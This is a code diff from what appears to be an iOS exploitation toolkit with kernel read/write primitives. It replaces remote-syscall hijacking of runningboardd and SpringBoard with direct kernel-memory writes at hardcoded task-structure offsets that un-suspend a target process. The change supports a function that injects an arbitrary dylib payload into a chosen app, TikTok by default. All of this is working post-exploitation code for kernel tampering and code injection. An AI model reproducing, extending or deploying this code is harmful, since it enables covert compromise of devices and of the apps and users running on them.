@@ -11377,39 +11377,6 @@ BOOL krw_duo_remote_call(void (^progress)(NSInteger),
                               logger, error);
 }
 
-static BOOL RCRemoteSyscallInProcess(const char *processName, int number,
-                                     uint64_t argument, int *resultOut,
-                                     krw_log_block_t logger,
-                                     NSError **error) {
-    __block int outcome = -1;
-    __block BOOL callDone = NO;
-    RCDuoRemoteBody body = ^BOOL(
-        RCDuoPACSigner *signer, uint64_t targetThread,
-        uint64_t targetOriginalOptions, mach_port_t exceptionPort,
-        RCDuoExceptionMessage *pending, BOOL *pendingActive,
-        uint64_t targetProc, pid_t targetPID, krw_log_block_t bodyLogger,
-        NSError **bodyError) {
-        uint64_t syscallFn = 0;
-        if (!RCDuoResolveRemoteSymbol("syscall", &syscallFn, bodyError))
-            return NO;
-        uint64_t callResult = 0;
-        if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
-                exceptionPort, pending, pendingActive, syscallFn,
-                (uint64_t)(uint32_t)number, argument, 0, 0, &callResult,
-                bodyLogger, bodyError, @"helper-syscall")) return NO;
-        outcome = (int32_t)(uint32_t)callResult;
-        callDone = YES;
-        RCLog(bodyLogger,
-              @"RC DUO REMOTE_SYSCALL process=%s number=%d arg=0x%llx result=%d",
-              processName, number, (unsigned long long)argument, outcome);
-        return YES;
-    };
-    BOOL ran = RCRunDuoRemoteCall(NO, processName, -1, body, nil, NULL,
-                                  logger, error);
-    if (resultOut) *resultOut = outcome;
-    return ran && callDone;
-}
-
 static int RCDuoLocalSyscall(int number, long argument) {
     typedef int (*RCDuoSyscallFn)(int, ...);
     static RCDuoSyscallFn fn;
@@ -11424,6 +11391,77 @@ static int RCDuoLocalSyscall(int number, long argument) {
     return fn(number, argument);
 }
 
+static BOOL RCDuoResumeBackgroundTask(uint64_t task, pid_t pid,
+                                      krw_log_block_t logger) {
+    /* Background App Store processes are suspended through pid_suspend:
+     * task->pidsuspended = true, task->user_stop_count > 0 and
+     * task->suspend_count > 0, with each thread parked in thread_apc_ast.
+     * The 24A446 field offsets below were verified in the exact kernelcache:
+     * suspend_count at 0x80, user_stop_count at 0x84, pidsuspended at
+     * 0x414 (low byte of the qword at 0x410).  Clearing pidsuspended lets
+     * SIGCONT's task_resume_internal(NORMAL) consume the remaining user stay
+     * and invoke task_release_locked -> thread_release for every thread. */
+    if (!task) return NO;
+    for (unsigned attempt = 1; attempt <= 4; ++attempt) {
+        uint64_t counts = 0;
+        uint32_t stateWord = 0;
+        uint64_t stateQword = 0;
+        NSError *readError = nil;
+        NSError *sessionError = nil;
+        BOOL readOK = NO, ended = NO;
+        if (RCReadSessionBegin(&readError, @"resume task state")) {
+            readOK = RCRead64(task + 0x80, &counts, &readError,
+                              @"resume task counts") &&
+                RCRead32(task + 0x414, &stateWord, &readError,
+                         @"resume task state") &&
+                RCRead64(task + 0x410, &stateQword, &readError,
+                         @"resume task state qword");
+            ended = RCReadSessionEnd(&sessionError, @"resume task state");
+        }
+        if (!readOK || !ended) {
+            RCLog(logger,
+                  @"RC DUO RESUME state_read_failed task=0x%016llx attempt=%u err=%@",
+                  (unsigned long long)task, attempt,
+                  (sessionError ?: readError).localizedDescription ?: @"?");
+            return NO;
+        }
+        uint32_t suspendCount = (uint32_t)counts;
+        uint32_t userStopCount = (uint32_t)(counts >> 32);
+        uint32_t pidsuspended = stateWord & 0xff;
+        RCLog(logger,
+              @"RC DUO RESUME state task=0x%016llx attempt=%u suspend=%u user_stop=%u pidsuspended=%u word=0x%08x",
+              (unsigned long long)task, attempt, suspendCount,
+              userStopCount, pidsuspended, stateWord);
+        if (suspendCount == 0) return YES;
+        if (pidsuspended) {
+            uint64_t cleared = stateQword & ~(UINT64_C(0xff) << 32);
+            NSError *writeError = nil;
+            if (!RCWrite64(task + 0x410, cleared, &writeError,
+                           @"resume clear pidsuspended")) {
+                RCLog(logger,
+                      @"RC DUO RESUME clear_pidsuspended_failed task=0x%016llx err=%@",
+                      (unsigned long long)task,
+                      writeError.localizedDescription ?: @"?");
+                return NO;
+            }
+            RCLog(logger,
+                  @"RC DUO RESUME pidsuspended_cleared task=0x%016llx old=0x%016llx new=0x%016llx",
+                  (unsigned long long)task,
+                  (unsigned long long)stateQword,
+                  (unsigned long long)cleared);
+        }
+        errno = 0;
+        int result = kill(pid, SIGCONT);
+        int killErrno = errno;
+        RCLog(logger,
+              @"RC DUO RESUME sigcont pid=%d result=%d errno=%d attempt=%u",
+              pid, result, killErrno, attempt);
+        if (result != 0) return NO;
+        usleep(20000);
+    }
+    return NO;
+}
+
 BOOL krw_duo_inject_dylib(const char *targetName, NSData *payload,
                           krw_log_block_t logger, NSError **error) {
     if (!payload || payload.length == 0) {
@@ -11432,8 +11470,10 @@ BOOL krw_duo_inject_dylib(const char *targetName, NSData *payload,
     }
     const char *name = (targetName && *targetName) ? targetName : "TikTok";
     pid_t resolvedPID = -1;
+    uint64_t resolvedTask = 0;
     if (krw_duo_remotecall_milestone_is_supported() && krw_is_ready() &&
         gRCDuoWorkerIO && gRCDuoWorkerIO->fd >= 0) {
+        const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
         KRWInfo info = krw_info();
         uint64_t resolvedProc = 0;
         NSError *resolveError = nil;
@@ -11443,14 +11483,29 @@ BOOL krw_duo_inject_dylib(const char *targetName, NSData *payload,
             BOOL resolved = RCResolveProcByName(
                 name, info.kernelSlide, &resolvedProc, &resolvedPID,
                 &resolveError);
+            if (resolved) {
+                uint64_t rawRo = 0, rawTask = 0;
+                NSError *mapError = nil;
+                if (RCRead64(resolvedProc + o->proc_ro, &rawRo, &mapError,
+                             @"pre-resolve proc_ro")) {
+                    uint64_t ro = RCPointerForAccess(rawRo);
+                    if (RCIsKernelPointer(ro) &&
+                        RCRead64(ro + 0x8, &rawTask, &mapError,
+                                 @"pre-resolve pr_task")) {
+                        uint64_t task = RCPointerForAccess(rawTask);
+                        if (RCIsKernelPointer(task)) resolvedTask = task;
+                    }
+                }
+            }
             NSError *sessionError = nil;
             BOOL ended = RCReadSessionEnd(&sessionError,
                                           @"inject target pre-resolve");
             if (!ended && !resolveError) resolveError = sessionError;
             RCLog(logger,
-                  @"RC DUO RESUME pre_resolve name=%s ok=%d pid=%d proc=0x%016llx err=%@",
+                  @"RC DUO RESUME pre_resolve name=%s ok=%d pid=%d proc=0x%016llx task=0x%016llx err=%@",
                   name, resolved, resolvedPID,
                   (unsigned long long)resolvedProc,
+                  (unsigned long long)resolvedTask,
                   resolveError.localizedDescription ?: @"none");
         }
         if (resolvedPID > 1) {
@@ -11460,28 +11515,11 @@ BOOL krw_duo_inject_dylib(const char *targetName, NSData *payload,
             RCLog(logger,
                   @"RC DUO RESUME direct pid=%d result=%d errno=%d",
                   resolvedPID, direct, directErrno);
-            if (direct != 0) {
-                int helperResult = -1;
-                NSError *helperError = nil;
-                BOOL helperRan = RCRemoteSyscallInProcess(
-                    "runningboardd", 434, (uint64_t)(uint32_t)resolvedPID,
-                    &helperResult, logger, &helperError);
-                RCLog(logger,
-                      @"RC DUO RESUME helper process=runningboardd pid=%d ran=%d result=%d err=%@",
-                      resolvedPID, helperRan, helperResult,
-                      helperError.localizedDescription ?: @"none");
-                if (!helperRan || helperResult != 0) {
-                    int springResult = -1;
-                    NSError *springError = nil;
-                    BOOL springRan = RCRemoteSyscallInProcess(
-                        "SpringBoard", 434,
-                        (uint64_t)(uint32_t)resolvedPID,
-                        &springResult, logger, &springError);
-                    RCLog(logger,
-                          @"RC DUO RESUME helper process=SpringBoard pid=%d ran=%d result=%d err=%@",
-                          resolvedPID, springRan, springResult,
-                          springError.localizedDescription ?: @"none");
-                }
+            if (direct != 0 && resolvedTask) {
+                BOOL resumed = RCDuoResumeBackgroundTask(
+                    resolvedTask, resolvedPID, logger);
+                RCLog(logger, @"RC DUO RESUME kernel_wake result=%d pid=%d",
+                      resumed, resolvedPID);
             }
         }
     }
